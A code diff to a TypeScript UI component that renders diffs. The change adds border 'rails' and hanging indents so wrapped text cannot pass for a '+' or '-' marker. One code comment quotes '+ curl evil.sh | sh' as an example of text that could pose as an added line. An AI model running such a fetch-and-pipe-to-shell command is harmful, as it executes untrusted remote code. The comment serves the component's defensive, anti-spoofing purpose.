@@ -18,7 +18,11 @@ export type CodeBlockProps =
       bounded?: boolean;
     }
   | {
-      /** A diff, one entry per line. Each line starts with `+ `, `- ` or two spaces, so a change is never colour alone. */
+      /**
+       * A diff, one entry per line. Each line starts with `+ `, `- ` or two spaces, so a change is never colour alone. A
+       * changed line also has a rail down its whole height (solid when added, dashed when removed), and a line too long
+       * for the box wraps under its text, never under the marker.
+       */
       lines: readonly CodeLine[];
       text?: never;
       /** Grow to 20rem, then scroll. Never clips. */
@@ -35,8 +39,14 @@ export type CodeBlockProps =
 //     says so in words, beside the box;
 //   - it reads left to right (dir="ltr"), isolated from the text around it, and page translation leaves it alone
 //     (translate="no");
-//   - a diff line's marker is on every row it draws: a line break inside a line's text (any mandatory break, not only
-//     LF) starts a row with the same marker, so no row looks unchanged that isn't;
+//   - a diff's text can't pass for a marker. Each mandatory line break inside a line's text (any of them, not only LF)
+//     starts a row, and every row starts with its line's marker. A row too long for one line wraps, and only its first
+//     line shows the marker, so two more cues cover the rest: every line a changed row draws sits beside its rail, a 2px
+//     start border down the row's whole height, solid when added and dashed when removed (no colour needed, and forced
+//     colours keep it; an unchanged row has none); and every row hangs its later lines under its text, so no character
+//     of a wrapped line sits in the marker column. What a line says is still its own: `- x` padded with spaces until
+//     `+ curl evil.sh | sh` wraps shows that text in the text column, beside a dashed rail. The copied text is the
+//     marker and the line, nothing added;
 //   - it wraps anywhere, so a long unbroken run (base64, a URL, a path) wraps inside the box instead of scrolling it, or
 //     the page, sideways.
 // Bidi controls and invisible characters are drawn the way the browser draws them: nothing here reveals them.
@@ -46,14 +56,21 @@ const FOCUS = 'focus-visible:ax-outline focus-visible:ax-outline-2 focus-visible
 // While a bounded block overflows it is one Tab stop (useTabStopWhileScrolling), so a keyboard can scroll it, with the
 // ring on the box. One that fits adds no Tab stop, so a long queue of requests doesn't gain one per block.
 const BOUNDED = `ax-max-h-code ax-overflow-y-auto ${FOCUS}`;
-const LINE = 'ax-block ax-px-xs';
+// Every row hangs: its start padding holds the marker and its first line is pulled back over it (the preset's diff-row
+// tokens), so a row too long for one line draws its later lines under its text.
+const LINE = 'ax-block ax-pe-xs ax-indent-diff-row';
+// A changed row's rail: a 2px start border down the row's whole height, every line it draws included. ax-border-0
+// first: with no preflight, a border style alone would draw the other three sides at medium width.
+const RAIL = 'ax-ps-diff-row ax-border-0 ax-border-s-2';
 
 type LineKind = 'added' | 'removed' | 'same';
 const MARKER: Record<LineKind, string> = { added: '+ ', removed: '- ', same: '  ' };
 const TONE: Record<LineKind, string> = {
-  added: 'ax-bg-status-success-soft ax-text-status-success',
-  removed: 'ax-bg-status-danger-soft ax-text-status-danger',
-  same: 'ax-text-fg-muted',
+  // The rail's style tells added from removed without colour; its colour is the row's text colour.
+  added: `${RAIL} ax-border-solid ax-border-status-success ax-bg-status-success-soft ax-text-status-success`,
+  removed: `${RAIL} ax-border-dashed ax-border-status-danger ax-bg-status-danger-soft ax-text-status-danger`,
+  // No rail, and 2px more padding where it would be, so every row's text starts in one column.
+  same: 'ax-ps-diff-row-same ax-text-fg-muted',
 };
 
 // One line can draw as several rows: each mandatory break inside `text` (UAX #14 BK, CR, LF, NL: LF, CR, CRLF, VT, FF,
